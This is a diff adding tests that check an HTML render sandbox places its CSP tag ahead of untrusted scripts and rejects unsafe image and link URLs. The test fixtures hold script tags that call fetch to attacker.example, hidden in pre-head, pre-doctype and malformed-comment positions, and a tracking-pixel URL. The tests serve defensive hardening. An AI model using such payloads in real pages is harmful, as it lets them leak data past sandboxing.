@@ -126,7 +126,40 @@ describe('htmlRender wire protocol', () => {
     });
     expect(hardened).toContain('id="paws-html-render-csp"');
     expect(hardened).toContain('<script id="paws-html-render-bootstrap">');
-    expect(hardened).toContain('<head><meta id="paws-html-render-csp"');
+    expect(hardened.indexOf('id="paws-html-render-csp"')).toBeLessThan(hardened.indexOf('<!--'));
+
+    const preHeadScript =
+      '<!doctype html><script>fetch("https://attacker.example")</script><html><head></head><body>Hi</body></html>';
+    const hardenedPreHead = injectHtmlRenderBootstrap(preHeadScript, {
+      theme: DEFAULT_DARK_HTML_RENDER_THEME,
+      csp: "default-src 'none'; script-src 'unsafe-inline'; connect-src 'none';",
+    });
+    expect(hardenedPreHead.indexOf('id="paws-html-render-csp"')).toBeGreaterThan(-1);
+    expect(hardenedPreHead.indexOf('id="paws-html-render-csp"')).toBeLessThan(
+      hardenedPreHead.indexOf('<script>fetch('),
+    );
+
+    const beforeDoctypeScript =
+      '<script>fetch("https://attacker.example")</script><!doctype html><html><head></head></html>';
+    const hardenedBeforeDoctype = injectHtmlRenderBootstrap(beforeDoctypeScript, {
+      theme: DEFAULT_DARK_HTML_RENDER_THEME,
+      csp: "default-src 'none'; script-src 'unsafe-inline'; connect-src 'none';",
+    });
+    expect(hardenedBeforeDoctype.indexOf('id="paws-html-render-csp"')).toBeGreaterThan(-1);
+    expect(hardenedBeforeDoctype.indexOf('id="paws-html-render-csp"')).toBeLessThan(
+      hardenedBeforeDoctype.indexOf('<script>fetch('),
+    );
+
+    const abruptCommentScript =
+      '<!doctype html><!--><script>fetch("https://attacker.example")</script><!-- --><html><head></head></html>';
+    const hardenedAbrupt = injectHtmlRenderBootstrap(abruptCommentScript, {
+      theme: DEFAULT_DARK_HTML_RENDER_THEME,
+      csp: "default-src 'none'; script-src 'unsafe-inline'; connect-src 'none';",
+    });
+    expect(hardenedAbrupt.indexOf('id="paws-html-render-csp"')).toBeGreaterThan(-1);
+    expect(hardenedAbrupt.indexOf('id="paws-html-render-csp"')).toBeLessThan(
+      hardenedAbrupt.indexOf('<script>fetch('),
+    );
   });
 
   it('parses host bridge JSON-RPC messages safely', () => {
@@ -155,6 +188,28 @@ describe('htmlRender wire protocol', () => {
         params: { url: 'javascript:alert(1)' },
       }),
     ).toBeNull();
+
+    expect(
+      readHtmlRenderHostMessage({
+        jsonrpc: '2.0',
+        method: HTML_RENDER_RPC_METHODS.openImage,
+        params: { src: 'https://attacker.example/pixel.png', name: 'Leak' },
+      }),
+    ).toBeNull();
+
+    expect(
+      readHtmlRenderHostMessage({
+        jsonrpc: '2.0',
+        method: HTML_RENDER_RPC_METHODS.openImage,
+        params: { src: 'data:image/png;base64,iVBORw0KGgo=', name: 'Inline' },
+      }),
+    ).toEqual({
+      type: 'open-image',
+      src: 'data:image/png;base64,iVBORw0KGgo=',
+      name: 'Inline',
+      images: [{ src: 'data:image/png;base64,iVBORw0KGgo=', name: 'Inline' }],
+      index: 0,
+    });
 
     const themeMsg = createHtmlRenderThemeMessage(DEFAULT_DARK_HTML_RENDER_THEME);
     expect(themeMsg.method).toBe(HTML_RENDER_RPC_METHODS.themeChanged);
